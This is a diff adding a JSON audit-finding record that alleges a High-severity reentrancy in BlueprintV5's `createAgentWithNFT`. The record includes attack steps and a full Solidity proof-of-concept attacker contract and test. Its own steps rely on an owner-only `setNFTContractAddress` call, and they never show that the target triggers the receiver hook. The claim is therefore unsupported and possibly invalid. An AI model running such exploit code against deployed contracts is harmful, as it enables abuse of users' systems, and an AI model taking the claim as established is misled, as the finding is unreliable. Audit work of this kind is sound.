@@ -1,0 +1,50 @@
+{
+ "report_id": "9112",
+ "claimed_severity": "High",
+ "title": "Reentrancy through ERC721 `onERC721Received` callback in `createAgentWithNFT` lets an attacker reuse one NFT tokenId to create unlimited agents",
+ "target_contracts": [
+  "BlueprintCore",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "createAgentWithNFT",
+  "createAgent",
+  "createAgentWithToken",
+  "createAgentWithWhitelistUsers",
+  "setNFTContractAddress",
+  "checkNFTOwnership",
+  "createCommonProjectIDAndDeploymentRequest"
+ ],
+ "preconditions": [
+  "nftContractAddress is set (e.g. 0x7D8be0Dd8915E3511fFDDABDD631812be824f578) and can be updated by the owner via setNFTContractAddress",
+  "Attacker owns at least one tokenId whose nftTokenIdMap entry is still Status.Init",
+  "The NFT contract interacting with createAgentWithNFT is attacker-controlled or otherwise triggers the ERC721 receiver hook on transfer",
+  "nftTokenIdMap[tokenId] is written to Status.Pickup only after the NFT ownership check and deployment-request creation"
+ ],
+ "attacker_capabilities": [
+  "Deploy an attacker-controlled IERC721-compatible contract implementing onERC721Received",
+  "Have that contract be the configured nftContractAddress (or hold a token from a collection whose transfer path invokes the receiver hook)",
+  "Call createAgentWithNFT as the token owner"
+ ],
+ "attack_steps": [
+  "Attacker deploys ReentrantNFT, an ERC721-compatible contract whose ownerOf(tokenId) returns the attacker contract and whose transfer/mint path calls onERC721Received on the recipient",
+  "Attacker calls createAgentWithNFT(projectId, \"proposal\", address(0), \"https://x\", 1)",
+  "Inside createAgent(), nftTokenIdMap[1] is still Status.Init so the require passes and checkNFTOwnership succeeds",
+  "The NFT interaction invokes onERC721Received on the attacker contract",
+  "From the hook, the attacker re-enters createAgentWithNFT with the same tokenId; nftTokenIdMap[1] is still Status.Init so the guard passes again and a second deployment request is created",
+  "The hook returns and the outer frame finally writes nftTokenIdMap[1] = Status.Pickup, leaving the attacker with multiple CreateAgent events / deployment requests for one NFT"
+ ],
+ "claimed_impact": "The one-NFT-one-agent invariant enforced by nftTokenIdMap is bypassed, letting an attacker create an unbounded number of agents and deployment requests from a single NFT, consuming worker capacity and polluting deploymentIdList / latestDeploymentRequestID at only gas cost.",
+ "impact_type": "accounting",
+ "has_coded_poc": true,
+ "coded_poc": "// test/Reentrancy.t.sol\npragma solidity ^0.8.26;\n\nimport {BlueprintTest} from \"./BlueprintV5.t.sol\";\nimport {BlueprintV5} from \"../src/BlueprintV5.sol\";\nimport {IERC721} from \"@openzeppelin/contracts/token/ERC721/IERC721.sol\";\n\ncontract ReentrantNFT is IERC721 {\n    BlueprintV5 public blueprint;\n    bytes32 public projectId;\n    uint256 public tokenId = 1;\n    bool public reentered;\n\n    constructor(address _blueprint) {\n        blueprint = BlueprintV5(_blueprint);\n    }\n\n    function attack(bytes32 _projectId) external {\n        projectId = _projectId;\n        blueprint.createAgentWithNFT(_projectId, \"proposal\", address(0), \"https://x\", tokenId);\n    }\n\n    function onERC721Received(address, address, uint256, bytes calldata) external returns (bytes4) {\n        if (!reentered) {\n            reentered = true;\n            blueprint.createAgentWithNFT(projectId, \"proposal\", address(0), \"https://x\", tokenId);\n        }\n        return this.onERC721Received.selector;\n    }\n\n    function ownerOf(uint256) external view override returns (address) { return address(this); }\n    function balanceOf(address) external pure override returns (uint256) { return 1; }\n    function transferFrom(address, address, uint256) external override {}\n    function safeTransferFrom(address, address, uint256) external override {}\n    function safeTransferFrom(address, address, uint256, bytes calldata) external override {}\n    function approve(address, uint256) external override {}\n    function getApproved(uint256) external pure override returns (address) { return address(0); }\n    function setApprovalForAll(address, bool) external override {}\n    function isApprovedForAll(address, address) external pure override returns (bool) { return false; }\n    function supportsInterface(bytes4) external pure override returns (bool) { return true; }\n}\n\ncontract ReentrancyTest is BlueprintTest {\n    function test_reentrancy_via_onERC721Received() public {\n        ReentrantNFT nft = new ReentrantNFT(address(blueprint));\n        blueprint.setNFTContractAddress(address(nft));\n\n        nft.attack(projectId);\n\n        assertTrue(nft.reentered(), \"reentrancy did not occur\");\n    }\n}",
+ "report_functions": [
+  "checkNFTOwnership",
+  "createAgent",
+  "createAgentWithNFT",
+  "createAgentWithToken",
+  "createAgentWithWhitelistUsers",
+  "createCommonProjectIDAndDeploymentRequest",
+  "setNFTContractAddress"
+ ]
+}
